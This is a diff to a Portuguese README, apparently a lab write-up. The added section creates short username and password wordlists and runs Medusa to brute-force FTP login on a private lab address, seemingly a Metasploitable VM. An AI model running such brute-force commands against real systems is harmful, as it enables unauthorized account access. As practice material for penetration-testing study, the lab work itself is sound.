@@ -25,6 +25,25 @@ ifconfig
 
 <img width="721" height="317" alt="image" src="https://github.com/user-attachments/assets/88b5aa32-f981-4485-adfb-d30de81b8eb7" />
 
+## 2 Criando Wordlists
+```bash
+echo -e "user\nmsfadmin\nadmin\nroot" > users.txt
+```
+
+```bash
+echo -e "123456\npassword\nqwerty\nmsfadmin" > pass.txt
+```
+## 3. Brute-force attack com Medusa
+
+```bash
+medusa -h 192.168.56.103 -U users.txt -P pass.txt -M ftp -t 6
+```
+
+
+
+<img width="1322" height="517" alt="image" src="https://github.com/user-attachments/assets/a844f99d-17af-436c-aa4b-1dddc0e99289" />
+
+
 ## 2. Reconhecimento
 
 ### Mapeamento de serviços ativos
